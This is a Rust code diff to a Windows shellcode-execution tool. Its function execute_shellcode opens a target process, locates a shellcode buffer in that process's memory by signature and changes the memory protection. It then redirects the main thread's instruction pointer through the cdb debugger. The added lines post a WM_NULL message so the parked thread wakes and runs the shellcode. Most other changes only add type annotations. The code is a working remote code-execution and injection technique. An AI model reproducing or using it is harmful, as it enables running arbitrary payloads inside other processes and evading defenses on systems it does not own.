@@ -2,7 +2,7 @@ use crate::cdb::change_thread_rip;
 use crate::thread_enum::get_main_thread_id;
 use std::ffi::c_void;
 use widestring::U16CString;
-use windows::Win32::Foundation::{CloseHandle, GetLastError, HANDLE};
+use windows::Win32::Foundation::{CloseHandle, GetLastError, HANDLE, LPARAM, WPARAM};
 use windows::Win32::System::Diagnostics::Debug::ReadProcessMemory;
 use windows::Win32::System::Memory::{
     MEM_COMMIT, MEM_PRIVATE, MEMORY_BASIC_INFORMATION, PAGE_EXECUTE_READ, PAGE_EXECUTE_READWRITE,
@@ -10,6 +10,7 @@ use windows::Win32::System::Memory::{
     PAGE_READWRITE, PAGE_WRITECOPY, VirtualProtectEx, VirtualQueryEx,
 };
 use windows::Win32::System::SystemInformation::{GetNativeSystemInfo, SYSTEM_INFO};
+use windows::Win32::UI::WindowsAndMessaging::{PostThreadMessageW, WM_NULL};
 use windows::Win32::System::Threading::{
     OpenProcess, PROCESS_QUERY_INFORMATION, PROCESS_VM_OPERATION, PROCESS_VM_READ, Sleep,
 };
@@ -17,7 +18,7 @@ use windows::Win32::System::Threading::{
 const CHUNK_SIZE: usize = 1024 * 1024;
 
 pub fn execute_shellcode(process_id: u32, shellcode: &mut Vec<u8>, cdb_path: U16CString) -> bool {
-    let process_handle = unsafe {
+    let process_handle: HANDLE = unsafe {
         match OpenProcess(
             PROCESS_VM_OPERATION | PROCESS_VM_READ | PROCESS_QUERY_INFORMATION,
             false,
@@ -33,8 +34,8 @@ pub fn execute_shellcode(process_id: u32, shellcode: &mut Vec<u8>, cdb_path: U16
 
     println!("[+] OpenProcess OK (handle = {:?})", process_handle);
 
-    let bytes_to_copy = shellcode.len().min(16);
-    let mut signature = shellcode[..bytes_to_copy].to_vec();
+    let bytes_to_copy: usize = shellcode.len().min(16);
+    let mut signature: Vec<u8> = shellcode[..bytes_to_copy].to_vec();
 
     let mut result = find_pattern_in_remote_process(process_handle, &mut signature);
     if result == 0 {
@@ -48,12 +49,12 @@ pub fn execute_shellcode(process_id: u32, shellcode: &mut Vec<u8>, cdb_path: U16
         return false;
     }
 
-    let address = result as *const c_void;
-    let shellcode_size = shellcode.len();
+    let address: *const c_void = result as *const c_void;
+    let shellcode_size: usize = shellcode.len();
 
     println!("[+] Shellcode found at address 0x{:x}", result);
 
-    let mut mem_info = MEMORY_BASIC_INFORMATION::default();
+    let mut mem_info: MEMORY_BASIC_INFORMATION = MEMORY_BASIC_INFORMATION::default();
 
     if unsafe {
         VirtualQueryEx(
@@ -80,7 +81,7 @@ pub fn execute_shellcode(process_id: u32, shellcode: &mut Vec<u8>, cdb_path: U16
         );
     }
 
-    let mut old_protection = PAGE_PROTECTION_FLAGS(0);
+    let mut old_protection: PAGE_PROTECTION_FLAGS = PAGE_PROTECTION_FLAGS(0);
 
     println!(" \\___Changing Protection....");
     unsafe { Sleep(1000) }
@@ -119,6 +120,13 @@ pub fn execute_shellcode(process_id: u32, shellcode: &mut Vec<u8>, cdb_path: U16
         return false;
     }
 
+    // cdb only redirects where the thread resumes in user mode. It is still parked in
+    // GetMessage inside the kernel, so it takes a message for it to land on the shellcode.
+    if let Err(e) = unsafe { PostThreadMessageW(main_thread, WM_NULL, WPARAM(0), LPARAM(0)) } {
+        println!("[-] Could not wake thread {main_thread}: {e}");
+        return false;
+    }
+
     true
 }
 
@@ -126,16 +134,16 @@ fn find_pattern_in_remote_process(process_handle: HANDLE, pattern: &mut Vec<u8>)
     if pattern.is_empty() {
         return 0;
     }
-    let mut sys_info = SYSTEM_INFO::default();
+    let mut sys_info: SYSTEM_INFO = SYSTEM_INFO::default();
     unsafe { GetNativeSystemInfo(&mut sys_info) };
 
-    let min_addr = sys_info.lpMinimumApplicationAddress as usize;
-    let max_addr = sys_info.lpMaximumApplicationAddress as usize;
-    let pattern_size = pattern.len();
+    let min_addr: usize = sys_info.lpMinimumApplicationAddress as usize;
+    let max_addr: usize = sys_info.lpMaximumApplicationAddress as usize;
+    let pattern_size: usize = pattern.len();
 
     let mut buffer: Vec<u8> = Vec::with_capacity(CHUNK_SIZE + pattern_size);
-    let mut address = min_addr;
-    let mut mem_info = MEMORY_BASIC_INFORMATION::default();
+    let mut address: usize = min_addr;
+    let mut mem_info: MEMORY_BASIC_INFORMATION = MEMORY_BASIC_INFORMATION::default();
 
     while address < max_addr {
         unsafe {
@@ -149,12 +157,12 @@ fn find_pattern_in_remote_process(process_handle: HANDLE, pattern: &mut Vec<u8>)
                 address += sys_info.dwPageSize as usize;
                 continue;
             }
-            let region_base = mem_info.BaseAddress as usize;
-            let region_end = region_base + mem_info.RegionSize;
+            let region_base: usize = mem_info.BaseAddress as usize;
+            let region_end: usize = region_base + mem_info.RegionSize;
 
-            let is_private = mem_info.Type == MEM_PRIVATE;
-            let is_committed = mem_info.State == MEM_COMMIT;
-            let is_readable = (mem_info.Protect
+            let is_private: bool = mem_info.Type == MEM_PRIVATE;
+            let is_committed: bool = mem_info.State == MEM_COMMIT;
+            let is_readable: bool = (mem_info.Protect
                 & (PAGE_READONLY
                     | PAGE_READWRITE
                     | PAGE_EXECUTE_READ
@@ -163,7 +171,7 @@ fn find_pattern_in_remote_process(process_handle: HANDLE, pattern: &mut Vec<u8>)
                     | PAGE_EXECUTE_WRITECOPY))
                 .0
                 != 0;
-            let is_guarded = (mem_info.Protect & (PAGE_GUARD | PAGE_NOACCESS)).0 != 0;
+            let is_guarded: bool = (mem_info.Protect & (PAGE_GUARD | PAGE_NOACCESS)).0 != 0;
 
             if is_private
                 && is_committed
@@ -171,14 +179,14 @@ fn find_pattern_in_remote_process(process_handle: HANDLE, pattern: &mut Vec<u8>)
                 && !is_guarded
                 && mem_info.RegionSize >= pattern_size
             {
-                let mut carry = 0; // reset for every region
-                let mut chunk_address = region_base;
+                let mut carry: usize = 0; // reset for every region
+                let mut chunk_address: usize = region_base;
 
                 while chunk_address < region_end {
-                    let to_read = CHUNK_SIZE.min(region_end - chunk_address);
+                    let to_read: usize = CHUNK_SIZE.min(region_end - chunk_address);
                     buffer.resize(carry + to_read, 0);
 
-                    let mut bytes_read = 0;
+                    let mut bytes_read: usize = 0;
                     let _ = ReadProcessMemory(
                         process_handle,
                         chunk_address as *const c_void,
@@ -190,17 +198,17 @@ fn find_pattern_in_remote_process(process_handle: HANDLE, pattern: &mut Vec<u8>)
                         break; // nothing readable here, move on to the next region
                     }
 
-                    let total = carry + bytes_read;
+                    let total: usize = carry + bytes_read;
 
                     if let Some(i) = buffer[..total]
                         .windows(pattern_size)
-                        .position(|w| w == pattern.as_slice())
+                        .position(|w: &[u8]| w == pattern.as_slice())
                     {
                         return chunk_address - carry + i;
                     }
 
                     // Keep the tail so a pattern split across chunks is still found
-                    let keep = (pattern_size - 1).min(total);
+                    let keep: usize = (pattern_size - 1).min(total);
                     buffer.copy_within(total - keep..total, 0);
                     carry = keep;
 
